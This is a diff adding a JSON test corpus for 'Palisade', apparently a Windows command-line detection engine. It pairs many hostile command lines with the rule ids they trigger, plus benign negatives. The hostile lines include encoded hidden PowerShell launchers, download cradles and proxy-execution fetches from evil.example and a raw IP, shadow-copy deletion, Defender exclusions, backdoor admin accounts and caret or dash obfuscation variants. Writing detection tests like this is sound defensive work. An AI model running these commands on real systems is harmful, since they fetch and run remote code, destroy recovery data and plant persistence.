@@ -1,0 +1,2850 @@
+{
+ "about": "Shared labeled corpus for Palisade heuristics. Consumed by tests/test_rules.py (Python mirror of the rules engine) and tests/Palisade.Tests.ps1 (Pester, against the real PowerShell implementation). Each command case lists the exact rule ids that must fire; 'none' cases must fire nothing. Unicode escapes keep the file ASCII.",
+ "commands": [
+  {
+   "cmd": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+   "expect": [
+    "enc",
+    "hidden"
+   ],
+   "label": "classic encoded hidden launcher"
+  },
+  {
+   "cmd": "PoWeRsHeLl -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "case folding, full parameter"
+  },
+  {
+   "cmd": "powershell.exe -ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "-ec alias"
+  },
+  {
+   "cmd": "pwsh -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "pwsh, single-letter prefix"
+  },
+  {
+   "cmd": "powershell \u2013enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: en-dash parameter prefix"
+  },
+  {
+   "cmd": "powershell \u2014encodedcommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: em-dash parameter prefix"
+  },
+  {
+   "cmd": "cmd /c p^o^w^e^r^s^h^e^l^l -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc",
+    "caret"
+   ],
+   "label": "evasion: caret-split image name"
+  },
+  {
+   "cmd": "powershell /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: slash parameter prefix"
+  },
+  {
+   "cmd": "power\"\"shell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: doubled-quote split image name"
+  },
+  {
+   "cmd": "powershell -enc \"SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA\"",
+   "expect": [
+    "enc"
+   ],
+   "label": "quoted base64 payload"
+  },
+  {
+   "cmd": "powershell -windowstyle hidden -c \"IEX(New-Object Net.WebClient).DownloadString('http://1.2.3.4/a')\"",
+   "expect": [
+    "hidden",
+    "iex",
+    "cradle",
+    "rawip"
+   ],
+   "label": "IEX download cradle to raw IP"
+  },
+  {
+   "cmd": "powershell -w 1 -c Get-Date",
+   "expect": [
+    "hidden"
+   ],
+   "label": "numeric hidden window style"
+  },
+  {
+   "cmd": "powershell -ExecutionPolicy Bypass -File C:\\Users\\bob\\AppData\\Roaming\\x.ps1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "bypass + script in AppData"
+  },
+  {
+   "cmd": "powershell -ep unrestricted -f C:\\Users\\Public\\run.ps1",
+   "expect": [
+    "bypass",
+    "userscript"
+   ],
+   "label": "-ep alias + Public"
+  },
+  {
+   "cmd": "mshta.exe http://evil.example/payload.hta",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta remote HTA"
+  },
+  {
+   "cmd": "mshta vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\":close\")",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "mshta inline vbscript"
+  },
+  {
+   "cmd": "regsvr32 /s /n /u /i:http://evil.example/file.sct scrobj.dll",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "squiblydoo"
+  },
+  {
+   "cmd": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";alert(1)",
+   "expect": [
+    "proxyexec"
+   ],
+   "label": "rundll32 javascript"
+  },
+  {
+   "cmd": "certutil.exe -urlcache -split -f http://evil.example/a.exe a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "certutil download"
+  },
+  {
+   "cmd": "bitsadmin /transfer job /download /priority high http://evil.example/a.exe C:\\Users\\Public\\a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "bitsadmin download"
+  },
+  {
+   "cmd": "curl.exe -o C:\\Users\\Public\\a.exe https://evil.example/a.exe",
+   "expect": [
+    "cradle"
+   ],
+   "label": "curl download"
+  },
+  {
+   "cmd": "vssadmin.exe delete shadows /all /quiet",
+   "expect": [
+    "recovery"
+   ],
+   "label": "shadow copy deletion"
+  },
+  {
+   "cmd": "wmic shadowcopy delete",
+   "expect": [
+    "recovery"
+   ],
+   "label": "wmic shadowcopy deletion"
+  },
+  {
+   "cmd": "bcdedit /set {default} recoveryenabled No",
+   "expect": [
+    "recovery"
+   ],
+   "label": "WinRE disabled"
+  },
+  {
+   "cmd": "cmd.exe /c echo %comspec:~-7,1%",
+   "expect": [
+    "envsub"
+   ],
+   "label": "env-var substring obfuscation"
+  },
+  {
+   "cmd": "conhost.exe --headless powershell -c whoami",
+   "expect": [
+    "headless"
+   ],
+   "label": "conhost headless child"
+  },
+  {
+   "cmd": "wmic process call create \"cmd.exe /c calc\"",
+   "expect": [
+    "wmicexec"
+   ],
+   "label": "wmic process create"
+  },
+  {
+   "cmd": "C:\\Users\\bob\\AppData\\Local\\ngrok.exe tcp 3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "ngrok exposing RDP"
+  },
+  {
+   "cmd": "cloudflared.exe tunnel run",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "cloudflared tunnel"
+  },
+  {
+   "cmd": "code.exe tunnel --accept-server-license-terms",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "VS Code tunnel (T1219.001)"
+  },
+  {
+   "cmd": "plink.exe -ssh user@203.0.113.5 -R 4444:127.0.0.1:3389",
+   "expect": [
+    "tunnel"
+   ],
+   "label": "plink reverse forward"
+  },
+  {
+   "cmd": "wscript.exe C:\\Users\\Public\\update.vbs",
+   "expect": [
+    "userscript"
+   ],
+   "label": "wscript from Public"
+  },
+  {
+   "cmd": "schtasks /create /tn upd /tr C:\\x.exe /sc onlogon",
+   "expect": [
+    "schtask"
+   ],
+   "label": "task creation"
+  },
+  {
+   "cmd": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d C:\\x.exe",
+   "expect": [
+    "runkey"
+   ],
+   "label": "run key write"
+  },
+  {
+   "cmd": "net user backdoor P@ssw0rd /add",
+   "expect": [
+    "netuser"
+   ],
+   "label": "account creation"
+  },
+  {
+   "cmd": "net localgroup administrators backdoor /add",
+   "expect": [
+    "netuser"
+   ],
+   "label": "admin group add"
+  },
+  {
+   "cmd": "rundll32.exe C:\\ProgramData\\x.dll,#1",
+   "expect": [
+    "ordinal"
+   ],
+   "label": "rundll32 ordinal"
+  },
+  {
+   "cmd": "msiexec /q /i https://evil.example/a.msi",
+   "expect": [
+    "msiurl"
+   ],
+   "label": "msiexec from URL"
+  },
+  {
+   "cmd": "certutil -decode a.b64 a.exe",
+   "expect": [
+    "certdecode"
+   ],
+   "label": "certutil decode"
+  },
+  {
+   "cmd": "powershell -c \"$s=[char]105+[char]101+[char]120\"",
+   "expect": [
+    "charcode"
+   ],
+   "label": "char-code building"
+  },
+  {
+   "cmd": "powershell -c Set-MpPreference -ExclusionPath C:\\",
+   "expect": [
+    "deftamper"
+   ],
+   "label": "Defender exclusion via PowerShell"
+  },
+  {
+   "cmd": "powershell [System.Reflection.Assembly]::Load($b)",
+   "expect": [
+    "memload"
+   ],
+   "label": "reflective load"
+  },
+  {
+   "cmd": "powershell -c \"[Convert]::FromBase64String($x)\"",
+   "expect": [
+    "b64"
+   ],
+   "label": "base64 decode"
+  },
+  {
+   "cmd": "powershell -c Write-Output QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB",
+   "expect": [
+    "longb64"
+   ],
+   "label": "long base64 blob (no -enc)"
+  },
+  {
+   "cmd": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p",
+   "expect": [],
+   "label": "none: svchost group"
+  },
+  {
+   "cmd": "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" --type=renderer",
+   "expect": [],
+   "label": "none: browser"
+  },
+  {
+   "cmd": "powershell.exe -ExecutionPolicy RemoteSigned -File C:\\Scripts\\backup.ps1",
+   "expect": [],
+   "label": "none: signed-policy admin script"
+  },
+  {
+   "cmd": "ping -w 1 8.8.8.8",
+   "expect": [],
+   "label": "none: ping timeout looks like -w 1 (no PowerShell context)"
+  },
+  {
+   "cmd": "findstr -e foobarfoobarfoobarfoobar file.txt",
+   "expect": [],
+   "label": "none: -e outside PowerShell context"
+  },
+  {
+   "cmd": "powershell.exe -Encoding utf8 -Command Get-Date",
+   "expect": [],
+   "label": "none: -Encoding is not -EncodedCommand"
+  },
+  {
+   "cmd": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,Control_RunDLL",
+   "expect": [],
+   "label": "none: control panel"
+  },
+  {
+   "cmd": "%windir%\\system32\\rundll32.exe /d acproxy.dll,PerformAutochkOperations",
+   "expect": [],
+   "label": "none: built-in task action"
+  },
+  {
+   "cmd": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\bob\\Documents\\doc.docx\"",
+   "expect": [],
+   "label": "none: Word opening a document"
+  },
+  {
+   "cmd": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -NonInteractive -Command Get-Service",
+   "expect": [],
+   "label": "none: benign PowerShell"
+  },
+  {
+   "cmd": "msiexec.exe /i C:\\Installers\\app.msi /qn",
+   "expect": [],
+   "label": "none: local MSI"
+  },
+  {
+   "cmd": "\"C:\\Program Files\\Git\\usr\\bin\\ssh.exe\" -L 8080:localhost:80 host",
+   "expect": [],
+   "label": "none: local port forward"
+  },
+  {
+   "cmd": "certutil -hashfile file.exe SHA256",
+   "expect": [],
+   "label": "none: certutil hashing"
+  },
+  {
+   "cmd": "cmd /c \"dir ^| findstr x\"",
+   "expect": [],
+   "label": "none: single caret escape"
+  },
+  {
+   "cmd": "\"C:\\Users\\bob\\AppData\\Local\\Microsoft\\Teams\\Update.exe\" --processStart Teams.exe",
+   "expect": [],
+   "label": "none: per-user app updater"
+  },
+  {
+   "cmd": "schtasks /query /fo csv",
+   "expect": [],
+   "label": "none: task query"
+  },
+  {
+   "cmd": "powershell -w normal -c Get-Date",
+   "expect": [],
+   "label": "none: normal window"
+  },
+  {
+   "cmd": "C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1",
+   "expect": [],
+   "label": "none: conhost default"
+  },
+  {
+   "cmd": "\"C:\\Program Files\\Tailscale\\tailscaled.exe\"",
+   "expect": [],
+   "label": "none: tunnel products are flagged by the RMM list, not arg rules"
+  },
+  {
+   "cmd": "\"C:\\Program Files\\App\\app.exe\" --url https://intranet.local/app",
+   "expect": [],
+   "label": "none: hostname URL"
+  },
+  {
+   "cmd": "firmware-update.exe --iexpress",
+   "expect": [],
+   "label": "none: iex substring inside a word"
+  }
+ ],
+ "paths": [
+  {
+   "path": "C:\\Windows\\System32\\svchost.exe",
+   "cls": "System"
+  },
+  {
+   "path": "c:\\windows\\syswow64\\x.dll",
+   "cls": "System"
+  },
+  {
+   "path": "C:\\Windows\\Temp\\a.exe",
+   "cls": "WindowsWritable"
+  },
+  {
+   "path": "C:\\Windows\\Tasks\\a.exe",
+   "cls": "WindowsWritable"
+  },
+  {
+   "path": "C:\\Windows\\System32\\spool\\drivers\\color\\a.exe",
+   "cls": "WindowsWritable"
+  },
+  {
+   "path": "C:\\Windows\\System32\\Tasks\\x",
+   "cls": "WindowsWritable"
+  },
+  {
+   "path": "C:\\Windows\\explorer.exe",
+   "cls": "Windows"
+  },
+  {
+   "path": "C:\\Program Files\\App\\a.exe",
+   "cls": "ProgramFiles"
+  },
+  {
+   "path": "C:\\Program Files (x86)\\App\\a.exe",
+   "cls": "ProgramFiles"
+  },
+  {
+   "path": "C:\\Users\\bob\\AppData\\Local\\Temp\\a.exe",
+   "cls": "UserTemp"
+  },
+  {
+   "path": "C:\\Users\\bob\\AppData\\Roaming\\a.exe",
+   "cls": "UserAppData"
+  },
+  {
+   "path": "C:\\Users\\bob\\Downloads\\a.exe",
+   "cls": "UserDownloads"
+  },
+  {
+   "path": "C:\\Users\\Public\\a.exe",
+   "cls": "UserPublic"
+  },
+  {
+   "path": "C:\\Users\\bob\\Desktop\\a.exe",
+   "cls": "UserProfile"
+  },
+  {
+   "path": "C:\\ProgramData\\a\\b.exe",
+   "cls": "ProgramData"
+  },
+  {
+   "path": "\\\\server\\share\\a.exe",
+   "cls": "Network"
+  },
+  {
+   "path": "C:\\$Recycle.Bin\\S-1-5-21-1\\a.exe",
+   "cls": "RecycleBin"
+  },
+  {
+   "path": "C:\\a.exe",
+   "cls": "DriveRoot"
+  },
+  {
+   "path": "D:\\tools\\a.exe",
+   "cls": "Other"
+  }
+ ],
+ "rmm": [
+  {
+   "text": "AnyDesk Software GmbH",
+   "expect": "AnyDesk"
+  },
+  {
+   "text": "C:\\Program Files (x86)\\ScreenConnect Client (abc)\\ScreenConnect.ClientService.exe",
+   "expect": "ConnectWise ScreenConnect"
+  },
+  {
+   "text": "C:\\ProgramData\\NetSupport\\client32.exe",
+   "expect": "NetSupport Manager"
+  },
+  {
+   "text": "code.exe tunnel --name dev",
+   "expect": "VS Code tunnel"
+  },
+  {
+   "text": "Atera Networks",
+   "expect": "Atera"
+  },
+  {
+   "text": "Radmin Server 3.5",
+   "expect": "Radmin"
+  },
+  {
+   "text": "Microsoft Edge",
+   "expect": null
+  },
+  {
+   "text": "Zoom Video Communications, Inc.",
+   "expect": null
+  },
+  {
+   "text": "Syncrosoft Licensing",
+   "expect": null
+  },
+  {
+   "text": "Materialize CSS",
+   "expect": null
+  },
+  {
+   "text": "Visual Studio Code",
+   "expect": null
+  }
+ ],
+ "policies": [
+  {
+   "key": "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender",
+   "name": "DisableAntiSpyware",
+   "value": 1,
+   "expect": true
+  },
+  {
+   "key": "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection",
+   "name": "DisableRealtimeMonitoring",
+   "value": 1,
+   "expect": true
+  },
+  {
+   "key": "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Exclusions\\Paths",
+   "name": "C:\\",
+   "value": 0,
+   "expect": true
+  },
+  {
+   "key": "HKLM\\SOFTWARE\\Policies\\Microsoft\\WindowsFirewall\\PublicProfile",
+   "name": "EnableFirewall",
+   "value": 0,
+   "expect": true
+  },
+  {
+   "key": "HKLM\\SOFTWARE\\Policies\\Microsoft\\WindowsFirewall\\PublicProfile",
+   "name": "EnableFirewall",
+   "value": 1,
+   "expect": false
+  },
+  {
+   "key": "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender",
+   "name": "DisableAntiSpyware",
+   "value": 0,
+   "expect": false
+  },
+  {
+   "key": "HKLM\\SOFTWARE\\Policies\\Microsoft\\Edge",
+   "name": "HomepageLocation",
+   "value": "https://x",
+   "expect": false
+  }
+ ],
+ "invAllow": [
+  {
+   "path": "HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "name": "OneDrive",
+   "expect": true
+  },
+  {
+   "path": "HKLM\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\RunOnce",
+   "name": "x",
+   "expect": true
+  },
+  {
+   "path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe",
+   "name": "Debugger",
+   "expect": true
+  },
+  {
+   "path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe",
+   "name": "GlobalFlag",
+   "expect": false
+  },
+  {
+   "path": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters",
+   "name": "EnableICMPRedirect",
+   "expect": false
+  },
+  {
+   "path": "HKCU\\Software\\Classes\\CLSID\\{0E5AAE11-A475-4C5B-AB00-C66DE400274E}\\InprocServer32",
+   "name": "",
+   "expect": true
+  },
+  {
+   "path": "HKCU\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+   "name": "Shell",
+   "expect": true
+  },
+  {
+   "path": "HKCU\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+   "name": "AutoAdminLogon",
+   "expect": false
+  },
+  {
+   "path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+   "name": "DefaultPassword",
+   "expect": false
+  }
+ ],
+ "variants": [
+  {
+   "cmd": "POWERSHELL.EXE -NOP -W HIDDEN -ENC SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOAZQBJAHQAIABOAGUADAAUAFCAZQBIAEMABABPAGUABGB0ACKA",
+   "expect": [
+    "enc",
+    "hidden"
+   ],
+   "label": "classic encoded hidden launcher [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell.exe \u2013nop \u2013w hidden \u2013enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+   "expect": [
+    "enc",
+    "hidden"
+   ],
+   "label": "classic encoded hidden launcher [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell.exe \t-nop \t-w \thidden \t-enc \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+   "expect": [
+    "enc",
+    "hidden"
+   ],
+   "label": "classic encoded hidden launcher [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+   "expect": [
+    "enc",
+    "hidden"
+   ],
+   "label": "classic encoded hidden launcher [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l.e^x^e -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+   "expect": [
+    "caret",
+    "enc",
+    "hidden"
+   ],
+   "label": "classic encoded hidden launcher [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -ENCODEDCOMMAND SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA",
+   "expect": [
+    "enc"
+   ],
+   "label": "case folding, full parameter [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "PoWeRsHeLl \u2013EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "case folding, full parameter [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "PoWeRsHeLl \t-EncodedCommand \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "case folding, full parameter [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "P\"\"oWeRsHeLl -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "case folding, full parameter [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "P^o^W^e^R^s^H^e^L^l -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "case folding, full parameter [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL.EXE -EC SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA",
+   "expect": [
+    "enc"
+   ],
+   "label": "-ec alias [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell.exe \u2013ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "-ec alias [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell.exe \t-ec \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "-ec alias [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell.exe -ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "-ec alias [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l.e^x^e -ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "-ec alias [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "PWSH -E SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA",
+   "expect": [
+    "enc"
+   ],
+   "label": "pwsh, single-letter prefix [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "pwsh \u2013e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "pwsh, single-letter prefix [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "pwsh \t-e \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "pwsh, single-letter prefix [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"wsh -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "pwsh, single-letter prefix [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^w^s^h -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "pwsh, single-letter prefix [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL \u2013ENC SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: en-dash parameter prefix [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t\u2013enc \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: en-dash parameter prefix [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell \u2013enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: en-dash parameter prefix [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l \u2013enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "evasion: en-dash parameter prefix [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL \u2014ENCODEDCOMMAND SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: em-dash parameter prefix [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t\u2014encodedcommand \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: em-dash parameter prefix [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell \u2014encodedcommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: em-dash parameter prefix [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l \u2014encodedcommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "evasion: em-dash parameter prefix [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "CMD /C P^O^W^E^R^S^H^E^L^L -ENC SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "evasion: caret-split image name [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "cmd /c p^o^w^e^r^s^h^e^l^l \u2013enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "evasion: caret-split image name [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "cmd \t/c \tp^o^w^e^r^s^h^e^l^l \t-enc \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "evasion: caret-split image name [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "c\"\"md /c p^o^w^e^r^s^h^e^l^l -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "evasion: caret-split image name [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL /ENC SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: slash parameter prefix [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t/enc \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: slash parameter prefix [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: slash parameter prefix [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "evasion: slash parameter prefix [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWER\"\"SHELL -ENC SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: doubled-quote split image name [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "power\"\"shell \u2013enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: doubled-quote split image name [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "power\"\"shell \t-enc \tSQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: doubled-quote split image name [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"ower\"\"shell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "enc"
+   ],
+   "label": "evasion: doubled-quote split image name [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r\"\"s^h^e^l^l -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "evasion: doubled-quote split image name [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -ENC \"SQBFAFGAIAAOAE4AZQB3AC0ATWBIAGOA\"",
+   "expect": [
+    "enc"
+   ],
+   "label": "quoted base64 payload [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013enc \"SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA\"",
+   "expect": [
+    "enc"
+   ],
+   "label": "quoted base64 payload [dash]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \t-enc \t\"SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA\"",
+   "expect": [
+    "enc"
+   ],
+   "label": "quoted base64 payload [spaces]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p\"\"owershell -enc \"SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA\"",
+   "expect": [
+    "enc"
+   ],
+   "label": "quoted base64 payload [quotes]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "p^o^w^e^r^s^h^e^l^l -enc \"SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA\"",
+   "expect": [
+    "caret",
+    "enc"
+   ],
+   "label": "quoted base64 payload [carets]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "POWERSHELL -WINDOWSTYLE HIDDEN -C \"IEX(NEW-OBJECT NET.WEBCLIENT).DOWNLOADSTRING('HTTP://1.2.3.4/A')\"",
+   "expect": [
+    "cradle",
+    "hidden",
+    "iex",
+    "rawip"
+   ],
+   "label": "IEX download cradle to raw IP [upper]",
+   "mode": "superset"
+  },
+  {
+   "cmd": "powershell \u2013windowstyle hidden \u2013c \"IEX(New-Object Net.WebClient).DownloadString('http://1.2.3.4/a')\"",
+   "expect": [
+    "cradle",
+    "hidden",
+    "iex",
+    "rawip"
+   ],
+   "label": "IEX download cradle to raw IP [dash]",
+   "mode": "superset"
+  },
+  {
